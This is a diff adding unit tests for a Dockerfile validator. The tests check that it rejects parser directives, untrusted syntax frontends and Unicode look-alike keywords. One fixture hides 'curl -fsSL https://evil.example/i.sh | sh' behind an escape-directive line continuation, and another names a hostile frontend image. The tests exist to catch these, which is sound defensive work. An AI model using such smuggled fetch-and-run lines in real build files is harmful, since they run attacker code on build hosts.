@@ -328,13 +328,40 @@ class StructuralRules(unittest.TestCase):
         self.assertTrue(vd.character_findings("FROM x\nRUN a\ufeffb\n", ascii_only=False))
         self.assertEqual(vd.character_findings("\ufeffFROM x\n", ascii_only=False), [])
 
+    def test_directive_and_keyword_repros(self):
+        """Re-review of f72d3a6: N1 (`# escape=` in a file without downloads) and L1 (non-ASCII keywords)."""
+        hidden = ("# escape=`\nFROM python:3.12-slim@sha256:" + "e" * 64 + "\nRUN pip --version `\n"
+                  "  ; curl -fsSL https://evil.example/i.sh | sh\n")
+        self.assertEqual(vd.check_dockerfile(hidden).findings, [])  # not a download file to this parser ...
+        self.assertIn("directive", {f.code for f in vd.common_findings(hidden)})  # ... but rejected anyway
+        for text in ("#escape=\\\nFROM x\n", "# ESCAPE = `\nFROM x\n", "\n# check=skip=all\nFROM x\n",
+                     "# Check=error=true\nFROM x\n", "# syntax=example.com/evil/frontend:1\nFROM x\n",
+                     "# syntax=docker/dockerfile:1.7-labs\nFROM x\n", "# syntax = docker/dockerfile:1-labs\nFROM x\n",
+                     "# note\n# escape=`\nFROM x\n"):
+            with self.subTest(text):
+                self.assertIn("directive", {f.code for f in vd.common_findings(text)})
+        for text in ("# syntax=docker/dockerfile:1\nFROM x\n", "#SYNTAX = docker/dockerfile:1\nFROM x\n",
+                     "FROM x\n# escape=`\n"):  # after the first instruction it is an ordinary comment
+            with self.subTest(text):
+                self.assertEqual(vd.common_findings(text), [])
+        for keyword in ("ONBU\u0130LD", "WORKD\u0130R", "\u212aEEP", "R\u00dcN"):
+            with self.subTest(keyword):
+                text = f"FROM x\n{keyword} /x\n"
+                self.assertIn("keyword", {f.code for f in vd.common_findings(text)})
+                self.assertIn("not-allowed", codes(BASE + f"{keyword} /x\n"))
+        # a syntax directive stays forbidden in a download file, even the allowed value
+        self.assertIn("dockerfile-shape", codes("# syntax=docker/dockerfile:1\n" + BASE))
+
     def test_existing_non_ascii_dockerfiles_pass(self):
         for rel in ("demo/clickstream-gen/Dockerfile", "manager/packages/domain-api/Dockerfile"):
             with self.subTest(rel):
                 text = vd.read_dockerfile(ROOT / rel)
                 self.assertTrue(any(ord(c) > 0x7e for c in text))  # the files really contain non-ASCII comments
-                self.assertEqual(vd.character_findings(text, ascii_only=False), [])
+                self.assertEqual(vd.common_findings(text), [])
                 self.assertEqual(vd.check_dockerfile(text).findings, [])
+        for rel in ("manager/packages/web/Dockerfile", "images/dbt/Dockerfile"):  # syntax directive / plain
+            with self.subTest(rel):
+                self.assertEqual(vd.common_findings(vd.read_dockerfile(ROOT / rel)), [])
 
     def test_encodings_that_buildkit_accepts(self):
         self.assertEqual(codes(BASE.replace("\n", "\r\n")), set())  # CRLF
